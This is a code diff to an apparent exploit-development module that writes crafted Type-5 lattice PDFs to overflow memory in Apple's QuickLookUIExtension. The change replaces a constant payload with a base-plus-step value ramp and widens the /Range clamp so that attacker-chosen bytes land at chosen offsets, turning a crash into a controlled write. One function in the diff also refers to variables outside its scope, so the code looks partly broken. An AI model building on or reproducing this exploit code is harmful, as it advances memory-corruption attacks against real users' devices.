@@ -100,7 +100,23 @@ static const unsigned char kQLVerts[36] = {
 // CLAMPED - which is exactly why scanning 60 crash reports never found our AIM:
 // the bytes that reached the record were 1.0's, not ours.  Widening /Range to
 // [-RB RB] removes the clamp, so the stored bytes are AIM's bits verbatim.
-static int write_ql_aimed(const char *path, uint64_t bits, int ncomp, double rb) {
+// Build a Type-5 lattice PDF whose structure is byte-identical to the proven
+// QuickLookUIExtension crasher, differing ONLY in the /C0 literals.
+//
+// Component i's literal is "%.17g" of the double whose IEEE-754 bits are
+// (base + i*step), so CGFunctionEvaluate stores those exact 8 bytes at
+// record + 0x20 + i*8.  With step = 0 every component is the same value (the
+// behaviour that was measured and found NOT value-controlled); with step != 0
+// the overflow lays a RAMP of distinct values across the extension's frame,
+// which is what turns "a write somewhere" into "a write of a chosen value at a
+// chosen offset" - the fault address then names the component that landed in
+// the pointer slot.
+//
+// RB is the /Range half-width: the proven crasher's [0 1] clamps an out-of-range
+// literal before it is stored, which is why 60 crash reports never contained our
+// AIM.  [-RB RB] removes the clamp.
+static int write_ql_aimed(const char *path, uint64_t base, uint64_t step,
+                          int ncomp, double rb) {
     if (ncomp < 2) ncomp = 2;
     if (ncomp > 4096) ncomp = 4096;
     FILE *f = fopen(path, "wb");
@@ -124,9 +140,12 @@ static int write_ql_aimed(const char *path, uint64_t bits, int ncomp, double rb)
     fwrite(kQLVerts, 1, sizeof kQLVerts, f);
     fprintf(f, "\nendstream\nendobj\n");
     off[6] = ftell(f);
-    double d; memcpy(&d, &bits, 8);
     fprintf(f, "6 0 obj\n<< /FunctionType 2 /Domain [0 1] /N 1 /C0 [");
-    for (int i = 0; i < ncomp; i++) fprintf(f, "%s%.17g", i ? " " : "", d);
+    for (int i = 0; i < ncomp; i++) {
+        uint64_t bits = base + (uint64_t)i * step;
+        double d; memcpy(&d, &bits, 8);
+        fprintf(f, "%s%.17g", i ? " " : "", d);
+    }
     fprintf(f, "] /C1 [");
     for (int i = 0; i < ncomp; i++) fprintf(f, "%s%.17g", i ? " " : "", rb);
     fprintf(f, "] /Range [");
@@ -148,24 +167,26 @@ static void aimqlPresent(NSURL *url, uint64_t aim, int ncomp, UIViewController *
     ql.modalPresentationStyle = UIModalPresentationFullScreen;
     [host presentViewController:ql animated:YES completion:^{
         AvePost([NSString stringWithFormat:
-            @"AIMQL: presented AIM=0x%016llx R=%d - QuickLookUIExtension is overflowing with it",
-            (unsigned long long)aim, ncomp]);
+            @"AIMQL: presented AIMBASE=0x%016llx STEP=0x%016llx R=%d RB=%g - QuickLookUIExtension is overflowing with it",
+            (unsigned long long)aimbase, (unsigned long long)aimstep, ncomp, rb]);
     }];
 }
 
 NSString *ModAimViaQuickLook(void) {
     NSMutableString *out = [NSMutableString string];
-    uint64_t aim   = envHex("AIM",  0x0000414142434445ULL);
-    int      ncomp = envInt("R", 136);          // the /Range dimension = the aim dial
-    double   rb    = 1.0;
-    const char *rbe = getenv("RB");             // /Range half-width: the clamp dial
+    uint64_t aimbase = envHex("AIM",     0x0000414142434445ULL);
+    uint64_t aimstep = envHex("AIMSTEP", 0);
+    int      ncomp   = envInt("R", 136);          // the /Range dimension = the aim dial
+    double   rb      = 1.0;
+    const char *rbe  = getenv("RB");              // /Range half-width: the clamp dial
     if (rbe && *rbe) rb = strtod(rbe, NULL);
 
     [out appendString:@"aimed Type-5 write, rendered by QuickLookUIExtension\n"];
     [out appendString:[NSString stringWithFormat:
-        @"  AIM = 0x%016llx\n  R   = %d (aim dial; nc = 1 for /DeviceGray)\n"
+        @"  AIMBASE = 0x%016llx\n  AIMSTEP = 0x%016llx (component i = base + i*step)\n"
+        @"  R   = %d (aim dial; nc = 1 for /DeviceGray)\n"
         @"  RB  = %.17g (/Range half-width; 1.0 = the proven crasher's clamp)\n",
-        (unsigned long long)aim, ncomp, rb]];
+        (unsigned long long)aimbase, (unsigned long long)aimstep, ncomp, rb]];
     [out appendString:@"structure: byte-identical to the proven crasher, /C0 literals replaced\n"];
 
     NSString *docs = [NSSearchPathForDirectoriesInDomains(NSDocumentDirectory,
@@ -174,7 +195,7 @@ NSString *ModAimViaQuickLook(void) {
     NSFileManager *fm = [NSFileManager defaultManager];
     [fm removeItemAtPath:dst error:nil];
 
-    int rc = write_ql_aimed(dst.fileSystemRepresentation, aim, ncomp, rb);
+    int rc = write_ql_aimed(dst.fileSystemRepresentation, aimbase, aimstep, ncomp, rb);
     if (rc != 0) {
         [out appendString:[NSString stringWithFormat:@"write_ql_aimed rc=%d\n", rc]];
         return out;
